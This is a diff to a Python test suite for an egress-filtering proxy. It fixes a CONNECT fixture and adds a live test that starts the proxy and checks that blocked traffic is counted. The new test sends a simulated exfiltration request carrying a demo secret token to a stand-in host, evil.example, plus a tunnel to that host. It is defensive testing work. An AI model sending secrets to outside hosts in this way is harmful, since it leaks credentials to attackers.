@@ -28,7 +28,8 @@ LINES = [
      "rule": "secret_url", "reason": "credential"},
     {"method": "GET", "url": "https://api.github.com/user?page=2", "action": "allow",
      "rule": "allow", "reason": "no signal"},
-    {"method": "CONNECT", "url": "https://api.github.com:443/", "action": "block",
+    # the shape serve actually writes for a tunnel: host:port, no scheme
+    {"method": "CONNECT", "url": "api.github.com:443", "action": "block",
      "rule": "host_not_allowed", "reason": "not on the allowlist"},
 ]
 
@@ -102,6 +103,54 @@ class SummaryTests(unittest.TestCase):
             cwd=ROOT, capture_output=True, text=True, timeout=120)
         self.assertEqual(proc.returncode, 1)
         self.assertIn("cannot read the log at", proc.stderr)
+
+    def test_the_summary_reads_the_log_serve_actually_writes(self):
+        """The fixtures above are my idea of the log. This is the log.
+
+        Read against real output, the tunnel line - "host:port" with no scheme - fell out
+        of the host counts entirely, because the code looked for "://". A hand-written
+        fixture cannot find that; a server can.
+        """
+        import re
+        import socket
+
+        policy = {"allow": ["127.0.0.1"], "block_unknown_hosts": True,
+                  "block_ip_literals": False, "allowed_ports": [80, 443],
+                  "secrets": ["DEMO-SECRET-0000-1111-2222-3333"]}
+        policy_path = tempfile.mkstemp(suffix=".json")[1]
+        with open(policy_path, "w", encoding="utf-8") as fh:
+            json.dump(policy, fh)
+        log_path = tempfile.mkstemp(suffix=".log")[1]
+        os.unlink(log_path)
+        proc = subprocess.Popen(
+            [sys.executable, "-m", "vajra", "egress", "serve", "--port", "0",
+             "--policy", policy_path, "--log", log_path],
+            cwd=ROOT, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
+        try:
+            announced = proc.stdout.readline()
+            port = int(re.search(r"127\.0\.0\.1:(\d+)", announced).group(1))
+            with socket.create_connection(("127.0.0.1", port), timeout=10) as sock:
+                sock.sendall(("GET http://evil.example/x?token=DEMO-SECRET-0000-1111-2222-3333 "
+                              "HTTP/1.1\r\nHost: 127.0.0.1\r\nConnection: close\r\n\r\n")
+                             .encode())
+                while sock.recv(4096):
+                    pass
+            with socket.create_connection(("127.0.0.1", port), timeout=10) as sock:
+                sock.sendall(b"CONNECT evil.example:443 HTTP/1.1\r\n"
+                             b"Host: evil.example:443\r\n\r\n")
+                sock.recv(200)
+        finally:
+            proc.terminate()
+            proc.wait(timeout=20)
+            os.unlink(policy_path)
+        with open(log_path, encoding="utf-8") as fh:
+            summary = egress_log.summarise(fh.read())
+        os.unlink(log_path)
+        self.assertEqual(summary["decisions"], 2)
+        self.assertEqual(summary["by_action"], {"block": 2})
+        self.assertEqual(summary["blocked_hosts"], {"evil.example": 2},
+                         "a tunnel was dropped from the host counts: %r"
+                         % (summary["blocked_hosts"],))
 
 
 if __name__ == "__main__":
